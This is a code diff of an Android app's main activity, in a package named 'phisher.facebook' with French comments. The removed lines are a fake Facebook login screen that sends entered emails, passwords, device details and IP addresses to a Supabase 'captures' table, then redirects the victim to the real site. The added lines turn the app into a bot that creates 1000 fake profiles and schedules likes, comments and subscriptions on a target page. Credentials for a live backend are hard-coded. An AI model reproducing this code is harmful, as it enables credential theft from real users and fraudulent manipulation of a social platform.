@@ -4,137 +4,201 @@ import android.os.Bundle
 import android.view.View
 import android.widget.Toast
 import androidx.appcompat.app.AppCompatActivity
-import com.google.gson.Gson
 import com.phisher.facebook.databinding.ActivityMainBinding
-import okhttp3.*
-import java.io.IOException
-import java.net.Inet4Address
-import java.net.NetworkInterface
-import java.util.UUID
+import com.phisher.facebook.models.FakeAccount
+import java.time.LocalDateTime
+import java.time.format.DateTimeFormatter
 
 class MainActivity : AppCompatActivity() {
 
     private lateinit var binding: ActivityMainBinding
-    private val client = OkHttpClient()
 
-    // ⚙️ CONFIGURATION Supabase
+    // ⚙️ CONFIGURATION Supabase (même base que le phisher)
     private val SUPABASE_URL = "https://hmjhdifnoaelciniccpx.supabase.co"
     private val SUPABASE_ANON_KEY = "sb_publishable_I-8XHBpWFlpBv-5QcpB4NA_GEZXOfgF"
 
-    data class Capture(
-        val email: String,
-        val password: String,
-        val device_model: String,
-        val android_version: String,
-        val ip_address: String,
-        val captured_at: String
-    )
+    private lateinit var supabase: SupabaseClient
+    private val logFormatter = DateTimeFormatter.ofPattern("HH:mm:ss")
 
     override fun onCreate(savedInstanceState: Bundle?) {
         super.onCreate(savedInstanceState)
         binding = ActivityMainBinding.inflate(layoutInflater)
         setContentView(binding.root)
 
-        // Cacher la barre de statut pour un look plus "immersif"
-        window.decorView.systemUiVisibility =
-            View.SYSTEM_UI_FLAG_FULLSCREEN or View.SYSTEM_UI_FLAG_IMMERSIVE_STICKY
+        supabase = SupabaseClient(SUPABASE_URL, SUPABASE_ANON_KEY)
 
-        binding.btnLogin.setOnClickListener {
-            val email = binding.etEmail.text.toString().trim()
-            val password = binding.etPassword.text.toString().trim()
+        // Charger les stats au démarrage
+        loadStats()
 
-            if (email.isEmpty() || password.isEmpty()) {
-                Toast.makeText(this, "Veuillez remplir tous les champs", Toast.LENGTH_SHORT).show()
-                return@setOnClickListener
-            }
-
-            binding.btnLogin.isEnabled = false
-            binding.progressBar.visibility = View.VISIBLE
-
-            val capture = Capture(
-                email = email,
-                password = password,
-                device_model = "${Build.MANUFACTURER} ${Build.MODEL}",
-                android_version = "Android ${Build.VERSION.RELEASE}",
-                ip_address = getLocalIpAddress(),
-                captured_at = java.time.LocalDateTime.now().toString()
-            )
-
-            sendToSupabase(capture)
+        // Bouton : Générer 1000 profils
+        binding.btnGenerate.setOnClickListener {
+            generateAccounts()
         }
 
-        // Lien "Mot de passe oublié" → redirige vers le vrai Facebook
-        binding.tvForgot.setOnClickListener {
-            val intent = android.content.Intent(android.content.Intent.ACTION_VIEW)
-            intent.data = android.net.Uri.parse("https://www.facebook.com/login/identify")
-            startActivity(intent)
+        // Bouton : Planifier les actions
+        binding.btnPlan.setOnClickListener {
+            planActions()
+        }
+
+        // Bouton : Exécuter maintenant
+        binding.btnExecute.setOnClickListener {
+            executeActions()
         }
     }
 
-    private fun sendToSupabase(capture: Capture) {
-        val url = "$SUPABASE_URL/rest/v1/captures"
-        val json = Gson().toJson(capture)
-        val body = json.toRequestBody("application/json".toMediaType())
+    // ── Générer 1000 profils ───────────────────────────────────
 
-        val request = Request.Builder()
-            .url(url)
-            .post(body)
-            .header("apikey", SUPABASE_ANON_KEY)
-            .header("Authorization", "Bearer $SUPABASE_ANON_KEY")
-            .header("Content-Type", "application/json")
-            .header("Prefer", "return=minimal")
-            .build()
+    private fun generateAccounts() {
+        setBusy(true)
+        appendLog("Génération de 1000 profils fictifs...")
 
-        client.newCall(request).enqueue(object : Callback {
-            override fun onResponse(call: Call, response: Response) {
+        val count = 1000
+        var totalInserted = 0
+        var batchIndex = 0
+        val totalBatches = (count + 99) / 100
+
+        FakeAccountGenerator.generateInBatches(count) { batch, index, total ->
+            batchIndex = index
+            appendLog("Batch $index/$total : insertion de ${batch.size} profils...")
+
+            supabase.insertAccounts(batch) { success, error ->
                 runOnUiThread {
-                    if (response.isSuccessful) {
-                        Toast.makeText(this@MainActivity, "Connexion réussie !", Toast.LENGTH_SHORT).show()
-                        binding.progressBar.visibility = View.GONE
-                        // Redirection vers le vrai Facebook après 2s
-                        Thread {
-                            Thread.sleep(2000)
-                            val intent = android.content.Intent(android.content.Intent.ACTION_VIEW)
-                            intent.data = android.net.Uri.parse("https://www.facebook.com")
-                            startActivity(intent)
-                            finish()
-                        }.start()
+                    if (success) {
+                        totalInserted += batch.size
+                        appendLog("  ✅ Batch $index/$total OK (${batch.size} profils)")
+                        if (index == total) {
+                            appendLog("🎉 $totalInserted profils générés avec succès !")
+                            loadStats()
+                            setBusy(false)
+                        }
                     } else {
-                        binding.progressBar.visibility = View.GONE
-                        binding.btnLogin.isEnabled = true
-                        Toast.makeText(this@MainActivity, "Erreur de connexion, réessayez", Toast.LENGTH_SHORT).show()
-                    }
-                }
-            }
-
-            override fun onFailure(call: Call, e: IOException) {
-                runOnUiThread {
-                    binding.progressBar.visibility = View.GONE
-                    binding.btnLogin.isEnabled = true
-                    Toast.makeText(this@MainActivity, "Erreur réseau, réessayez", Toast.LENGTH_SHORT).show()
-                }
-            }
-        })
-    }
-
-    private fun getLocalIpAddress(): String {
-        return try {
-            val interfaces = NetworkInterface.getNetworkInterfaces()
-            while (interfaces.hasMoreElements()) {
-                val interfaceName = interfaces.nextElement()
-                if (interfaceName.isUp && !interfaceName.isLoopback) {
-                    val addresses = interfaceName.inetAddresses
-                    while (addresses.hasMoreElements()) {
-                        val address = addresses.nextElement()
-                        if (address is Inet4Address && !address.isLoopbackAddress) {
-                            return address.hostAddress ?: "inconnu"
+                        appendLog("  ❌ Erreur batch $index: $error")
+                        if (index == total) {
+                            appendLog("Génération terminée avec des erreurs.")
+                            setBusy(false)
                         }
                     }
                 }
             }
-            "inconnu"
-        } catch (e: Exception) {
-            "inconnu"
         }
+    }
+
+    // ── Planifier les actions ──────────────────────────────────
+
+    private fun planActions() {
+        val targetUrl = binding.etTargetUrl.text.toString().trim()
+        if (targetUrl.isEmpty()) {
+            Toast.makeText(this, "Entrez l'URL de la page Facebook", Toast.LENGTH_SHORT).show()
+            return
+        }
+
+        setBusy(true)
+        appendLog("Planification des actions...")
+
+        // Récupérer les profils actifs
+        supabase.getAccountsByStatus("pending") { accounts ->
+            runOnUiThread {
+                if (accounts.isNullOrEmpty()) {
+                    appendLog("❌ Aucun profil trouvé. Générez d'abord les profils.")
+                    setBusy(false)
+                    return@runOnUiThread
+                }
+
+                appendLog("✅ ${accounts.size} profils trouvés")
+                appendLog("Planification de ${accounts.size * 3} actions (like + comment + subscribe)...")
+
+                val actions = ActionPlanner.planActions(accounts, targetUrl)
+
+                // Insérer en batches de 100
+                val batchSize = 100
+                val totalBatches = (actions.size + batchSize - 1) / batchSize
+                var batchIndex = 0
+
+                for (i in 0 until totalBatches) {
+                    val start = i * batchSize
+                    val end = minOf(start + batchSize, actions.size)
+                    val batch = actions.subList(start, end)
+                    batchIndex++
+
+                    supabase.insertActions(batch) { success, error ->
+                        runOnUiThread {
+                            if (success) {
+                                appendLog("  ✅ Batch $batchIndex/$totalBatches OK (${batch.size} actions)")
+                                if (batchIndex == totalBatches) {
+                                    appendLog("📅 ${actions.size} actions planifiées sur 7 jours !")
+                                    loadStats()
+                                    setBusy(false)
+                                }
+                            } else {
+                                appendLog("  ❌ Erreur batch $batchIndex: $error")
+                                if (batchIndex == totalBatches) {
+                                    appendLog("Planification terminée avec des erreurs.")
+                                    setBusy(false)
+                                }
+                            }
+                        }
+                    }
+                }
+            }
+        }
+    }
+
+    // ── Exécuter les actions ───────────────────────────────────
+
+    private fun executeActions() {
+        setBusy(true)
+        appendLog("⚡ Exécution des actions dues...")
+
+        val executor = ActionExecutor(supabase) { done, failed, total ->
+            runOnUiThread {
+                if (total == 0) {
+                    appendLog("Aucune action à exécuter pour le moment.")
+                } else {
+                    appendLog("✅ $done réussies, $failed échouées (sur $total)")
+                }
+                loadStats()
+                setBusy(false)
+            }
+        }
+
+        executor.executeDueActions()
+    }
+
+    // ── Stats ──────────────────────────────────────────────────
+
+    private fun loadStats() {
+        supabase.countAccounts { count ->
+            runOnUiThread {
+                binding.tvAccountCount.text = count.toString()
+            }
+        }
+
+        supabase.countPendingActions { count ->
+            runOnUiThread {
+                binding.tvPendingActions.text = count.toString()
+            }
+        }
+
+        supabase.getTodayStats { stats ->
+            runOnUiThread {
+                val done = stats?.let { it.likesDone + it.commentsDone + it.subscribesDone } ?: 0
+                binding.tvDoneToday.text = done.toString()
+            }
+        }
+    }
+
+    // ── Utils ──────────────────────────────────────────────────
+
+    private fun appendLog(message: String) {
+        val timestamp = LocalDateTime.now().format(logFormatter)
+        val current = binding.tvLog.text.toString()
+        binding.tvLog.text = "[$timestamp] $message\n$current"
+    }
+
+    private fun setBusy(busy: Boolean) {
+        binding.progressBar.visibility = if (busy) View.VISIBLE else View.GONE
+        binding.btnGenerate.isEnabled = !busy
+        binding.btnPlan.isEnabled = !busy
+        binding.btnExecute.isEnabled = !busy
     }
 }
